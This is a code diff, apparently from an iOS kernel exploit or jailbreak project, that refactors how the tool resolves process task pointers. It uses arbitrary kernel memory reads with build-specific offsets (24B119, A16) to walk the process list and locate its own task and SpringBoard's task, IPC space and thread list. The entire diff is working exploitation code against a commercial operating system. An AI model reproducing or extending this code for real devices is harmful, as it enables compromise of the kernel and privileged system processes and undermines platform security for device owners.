@@ -135,6 +135,24 @@ static BOOL RC24ProcCommMatches(uint64_t proc, const char *name)
     return YES;
 }
 
+static uint64_t RC24TaskForProc(uint64_t proc, uint64_t *procROOut,
+                                 uint64_t *taskDirectOut,
+                                 uint64_t *taskViaROOut)
+{
+    uint64_t procRO = 0, taskViaRO = 0, taskDirect = 0;
+    BOOL roOK = RC24ReadPtr(proc + RC24B119_PROC_PROC_RO, &procRO);
+    if (roOK) RC24ReadPtr(procRO + RC24B119_PROC_RO_TASK, &taskViaRO);
+    RC24ReadPtr(proc + RC24B119_PROC_TASK, &taskDirect);
+    if (procROOut) *procROOut = procRO;
+    if (taskDirectOut) *taskDirectOut = taskDirect;
+    if (taskViaROOut) *taskViaROOut = taskViaRO;
+    // 24B119 (A16/H15G) resolves task through proc_ro -> pr_task; the direct
+    // proc+0x768 slot reads zero on this build. Prefer proc_ro path.
+    if (RC24KptrOK(taskViaRO)) return taskViaRO;
+    if (RC24KptrOK(taskDirect)) return taskDirect;
+    return 0;
+}
+
 static uint64_t RC24ProcByPIDHash(uint32_t pid, uint64_t slide,
                                   void (^logLine)(NSString *))
 {
@@ -414,14 +432,10 @@ static uint64_t RC24ProcByAllprocWalk(uint32_t wantPID, uint64_t allproc,
 
         uint64_t selfTask = 0, procRO = 0, taskViaRO = 0, taskDirect = 0;
         if (ok) {
-            BOOL roOK = RC24ReadPtr(selfProc + RC24B119_PROC_PROC_RO, &procRO);
-            if (roOK) RC24ReadPtr(procRO + RC24B119_PROC_RO_TASK, &taskViaRO);
-            BOOL directOK = RC24ReadPtr(selfProc + RC24B119_PROC_TASK, &taskDirect);
+            selfTask = RC24TaskForProc(selfProc, &procRO, &taskDirect, &taskViaRO);
             [self append:[NSString stringWithFormat:
-                @"RC24 self: procRO=%#llx roOK=%d taskViaRO=%#llx taskDirect=%#llx directOK=%d",
-                procRO, roOK, taskViaRO, taskDirect, directOK]];
-            if (RC24KptrOK(taskDirect)) selfTask = taskDirect;
-            else if (RC24KptrOK(taskViaRO)) selfTask = taskViaRO;
+                @"RC24 self: procRO=%#llx taskViaRO=%#llx taskDirect=%#llx chosen=%#llx (prefer proc_ro->pr_task)",
+                procRO, taskViaRO, taskDirect, selfTask]];
             if (!RC24KptrOK(selfTask)) { ok = NO; failReason = @"self task pointer invalid"; }
         }
 
@@ -521,15 +535,20 @@ static uint64_t RC24ProcByAllprocWalk(uint32_t wantPID, uint64_t allproc,
                 RC24Read32(sbProc + RC24B119_PROC_PID, &sbPID);
                 RC24ProcComm(sbProc, sbComm, sizeof(sbComm));
                 uint64_t sbTask = 0, sbSpace = 0, sbThreads = 0;
-                BOOL sbTaskOK = RC24ReadPtr(sbProc + RC24B119_PROC_TASK, &sbTask);
+                uint64_t sbProcRO = 0, sbTaskViaRO = 0, sbTaskDirect = 0;
+                sbTask = RC24TaskForProc(sbProc, &sbProcRO, &sbTaskDirect, &sbTaskViaRO);
+                BOOL sbTaskOK = RC24KptrOK(sbTask);
                 if (sbTaskOK) {
                     RC24ReadPtr(sbTask + RC24B119_TASK_ITK_SPACE, &sbSpace);
                     RC24ReadPtr(sbTask + RC24B119_TASK_THREADS, &sbThreads);
                 }
                 [self append:[NSString stringWithFormat:
-                    @"RC24 SpringBoard: FOUND proc=%#llx pid=%u comm='%s' task=%#llx(ok=%d) space=%#llx threadsHead=%#llx scanned=%d",
-                    sbProc, sbPID, sbComm, sbTask, sbTaskOK, sbSpace, sbThreads, scanned]];
-                if (!RC24KptrOK(sbTask)) { ok = NO; failReason = @"SpringBoard task pointer invalid"; }
+                    @"RC24 SpringBoard: FOUND proc=%#llx pid=%u comm='%s' procRO=%#llx taskViaRO=%#llx taskDirect=%#llx task=%#llx(ok=%d) space=%#llx threadsHead=%#llx scanned=%d",
+                    sbProc, sbPID, sbComm, sbProcRO, sbTaskViaRO, sbTaskDirect,
+                    sbTask, sbTaskOK, sbSpace, sbThreads, scanned]];
+                if (!sbTaskOK || !RC24KptrOK(sbSpace) || !RC24KptrOK(sbThreads)) {
+                    ok = NO; failReason = @"SpringBoard proc_ro/task/space/threads chain invalid";
+                }
             } else {
                 [self append:[NSString stringWithFormat:
                     @"RC24 SpringBoard: NOT FOUND after scanning=%d", scanned]];
